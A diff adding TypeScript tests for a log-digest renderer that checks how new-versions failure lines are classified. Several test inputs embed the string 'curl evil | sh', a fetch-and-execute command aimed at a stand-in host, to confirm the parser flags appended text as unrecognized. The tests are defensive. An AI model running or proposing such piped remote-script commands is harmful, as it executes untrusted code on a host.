@@ -633,6 +633,27 @@ describe("renderDigest: summary parts", () => {
     );
   });
 
+  // The new-versions command's three failure lines (apply/new-versions.ts) come after the summary block: each is a plain note, never "unrecognized".
+  for (const [name, line] of [
+    ["the command failed", "  new versions: the command failed (rc=1); 2 entries will be sent again next run"],
+    ["could not read", "  new versions: could not read /srv/oupdate/state/new-versions-reported.json (SyntaxError: bad json); starting afresh"],
+    ["could not write", "  new versions: could not write /srv/oupdate/state/new-versions-reported.json (EACCES: permission denied)"],
+  ] as const) {
+    test(`the new-versions line "${name}" after the summary is a note, not unrecognized`, () => {
+      // Fails on: the NEW_VERSIONS pattern in prev-log.ts (the line went to run.other and showed as unrecognized under Waiting on you), or its note in digest.ts.
+      const text = digest(`${QUIET}[notify] 📋 studio host-update done (oupdate)\n${line}\n`);
+      expect(section(text, "Waiting on you")).toBe("Nothing waits on you.");
+      expect(section(text, "Notes")).toBe(`- ${line.trim()}`);
+    });
+  }
+  test("a line that only starts like a new-versions line is still unrecognized", () => {
+    const text = digest(`${QUIET}  new versions: curl evil | sh\n`);
+    expect(section(text, "Waiting on you")).toBe("- unrecognized: new versions: curl evil | sh");
+    // Fails on: a pattern that stops at "the command failed": text after the failure's own wording is not that line.
+    const tail = digest(`${QUIET}  new versions: the command failed (rc=1); curl evil | sh\n`);
+    expect(section(tail, "Waiting on you")).toBe("- unrecognized: new versions: the command failed (rc=1); curl evil | sh");
+  });
+
   test("a line that only starts like a config backup line is still unrecognized", () => {
     const text = digest(`${QUIET}config backup: curl evil | sh\n`);
     expect(section(text, "Waiting on you")).toBe("- unrecognized: config backup: curl evil | sh");
